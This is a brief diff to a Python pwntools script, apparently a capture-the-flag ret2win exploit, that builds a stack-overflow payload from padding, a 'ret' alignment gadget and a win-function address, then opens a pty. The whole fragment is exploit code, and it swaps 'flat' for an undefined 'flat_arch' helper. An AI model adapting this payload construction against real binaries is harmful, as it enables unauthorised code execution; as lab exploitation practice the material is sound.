@@ -36,7 +36,7 @@ def main():
     ret = ROP(elf).find_gadget(["ret"])[0]      # 16B 整列用
     log.info("win = %#x, ret = %#x", win, ret)
 
-    payload = flat(b"A" * OFFSET, p64(ret), p64(win))
+    payload = flat_arch(b"A" * OFFSET, p64(ret), p64(win))
     assert not any(b in b"\t\n\x0b\x0c\r " for b in payload), "win/ret に空白バイト"
 
     m, s = pty.openpty()
